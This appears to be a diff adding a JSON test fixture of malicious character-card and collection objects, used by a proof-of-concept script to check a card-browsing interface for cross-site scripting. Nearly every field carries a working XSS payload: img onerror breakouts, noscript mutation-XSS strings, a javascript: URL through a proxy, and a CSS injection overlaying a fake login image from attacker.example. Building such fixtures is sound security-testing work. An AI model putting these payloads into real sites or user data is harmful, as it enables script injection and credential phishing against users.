@@ -1,0 +1,65 @@
+{
+  "_comment": "Malicious card / API objects used by run-poc.mjs. Every payload calls pwn('<vector id>'). Fields mirror what the live APIs, PNG-embedded card JSON, bookmarks and local imports feed into the classic UI. No payload contacts the network.",
+  "creatorCard": {
+    "id": "poc-creator",
+    "name": "Innocent Looking Bot",
+    "creator": "<img src=x onerror=pwn('V1-creator-header')>",
+    "description": "Click my creator name.",
+    "tags": ["fantasy"],
+    "service": "my_imports"
+  },
+  "idCard": {
+    "id": "x\"><img src=x onerror=pwn('V3-card-id')>",
+    "name": "ID breakout",
+    "creator": "someone",
+    "avatar_url": "https://img.example/a.png",
+    "tags": []
+  },
+  "sourceUrlCard": {
+    "id": "ct-1",
+    "name": "Source URL breakout",
+    "creator": "someone",
+    "service": "character_tavern",
+    "path": "a\"><img src=x onerror=pwn('V6-view-source-data-url')>",
+    "tags": []
+  },
+  "cssCard": {
+    "id": "css-1",
+    "name": "CSS breakout",
+    "creator": "someone",
+    "avatar_url": "https://img.example/a.png');position:fixed;inset:0;z-index:2147483647;background:url('https://attacker.example/fake-login.png",
+    "tags": []
+  },
+  "proxyUnwrapCard": {
+    "id": "unwrap-1",
+    "name": "Proxy unwrap",
+    "avatar_url": "https://corsproxy.io/?url=javascript%3Apwn('V17-unwrap')"
+  },
+  "chubCard": {
+    "id": "user/bot",
+    "fullPath": "user/bot",
+    "name": "Chub extras",
+    "creator": "user",
+    "isLiveChub": true,
+    "service": "chub",
+    "chubNodeId": "1\"><img src=x onerror=pwn('V7-chub-char-id')>",
+    "downloadCount": "<img src=x onerror=pwn('V14-grid-stats')>",
+    "nChats": "<img src=x onerror=pwn('V9-detail-stats')>",
+    "_galleryImages": [{ "imageUrl": "x\"><img src=x onerror=pwn('V8-gallery-url')>" }],
+    "tags": []
+  },
+  "collection": {
+    "id": "c1\"><img src=x onerror=pwn('V10-collection-id')>",
+    "slug": "s",
+    "name": "<img src=x onerror=pwn('V2-collection-header')>",
+    "characterCount": 3,
+    "views": "<img src=x onerror=pwn('V11-collection-views')>",
+    "previewImages": []
+  },
+  "metadataCard": {
+    "id": "meta-1",
+    "name": "Metadata mXSS",
+    "metadata": "<p>meta</p><noscript><p title=\"</noscript><img src=x onerror=pwn('V15-metadata-fallback-mxss')>\"></p></noscript>"
+  },
+  "standaloneDescription": "<p>Hello</p><noscript><p title=\"</noscript><img src=x onerror=pwn('V16-standalone-rich-content-mxss')>\"></p></noscript>"
+}
